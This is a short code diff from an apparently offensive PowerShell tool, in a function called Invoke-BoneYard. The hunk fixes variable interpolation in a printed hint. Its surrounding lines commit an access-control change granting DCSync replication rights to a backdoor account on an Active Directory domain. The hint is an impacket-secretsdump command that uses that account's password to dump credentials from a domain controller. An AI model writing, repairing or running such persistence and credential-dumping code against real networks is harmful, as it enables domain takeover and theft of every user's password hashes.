@@ -1110,7 +1110,7 @@ function Invoke-BoneYard {
         $domainDE.ObjectSecurity = $acl
         $domainDE.CommitChanges()
         Write-Success "DCSync rights granted to $backAcct"
-        Write-Info "DCSync: impacket-secretsdump $backAcct:'$backPass'@<DC-IP>"
+        Write-Info "DCSync: impacket-secretsdump $($backAcct):'$backPass'@<DC-IP>"
     } catch {
         Write-Err "DCSync rights / backdoor account operation failed: $_"
     }
